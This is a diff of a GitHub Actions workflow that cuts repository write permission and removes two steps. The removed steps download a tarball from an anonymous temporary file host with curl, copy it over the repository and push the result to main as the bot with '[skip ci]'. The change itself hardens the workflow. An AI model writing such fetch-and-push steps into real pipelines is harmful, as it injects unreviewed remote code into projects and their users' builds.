@@ -6,7 +6,7 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: write
+  contents: read
   pages: write
   id-token: write
 
@@ -19,26 +19,6 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-
-      - name: Restore source bundle
-        run: |
-          if [ ! -f package.json ]; then
-            curl -fsSL "https://tmpfiles.org/dl/1797384178.779d996e93e2cecc/wtA6rop8C3WU/recoverai-src.tar.gz" -o /tmp/source.tar.gz
-            mkdir -p /tmp/source
-            tar -xzf /tmp/source.tar.gz -C /tmp/source
-            cp -a /tmp/source/. .
-          fi
-
-      - name: Commit restored source
-        run: |
-          git config user.name "github-actions[bot]"
-          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
-          git checkout -B main
-          git add -A
-          if ! git diff --cached --quiet; then
-            git commit -m "Add project source [skip ci]"
-            git push origin main
-          fi
 
       - uses: oven-sh/setup-bun@v2
         with:
